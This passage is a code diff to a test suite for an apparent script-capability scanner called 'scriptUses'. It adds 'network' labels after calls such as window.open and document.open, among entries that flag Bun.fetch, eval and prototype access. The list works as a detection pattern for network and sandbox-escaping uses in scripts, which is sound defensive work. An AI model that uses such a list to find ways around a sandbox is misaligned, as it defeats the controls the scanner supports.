@@ -948,7 +1756,9 @@ describe(scriptUses, () => {
       "eval Bun.fetch(u)",
       "eval new Bun.WebView()",
       'eval cron("x", "* * * * *", "t")',
+      "network",
       'globals open("about:blank")',
+      "network",
       "globals window.open",
       "eval globalThis.__lookupGetter__",
       "eval Object.getPrototypeOf({})",
@@ -986,7 +1796,9 @@ describe(scriptUses, () => {
       "network",
       'eval build.onLoad({ filter: /x/ }, () => ({ contents: s, loader: "js" }))',
       'globals document.open(u, "n", "f")',
+      "network",
       "globals document.open(...a)",
+      "network",
       "eval build.onResolve",
       "eval onLoad: l",
       "globals documentPictureInPicture.requestWindow()",
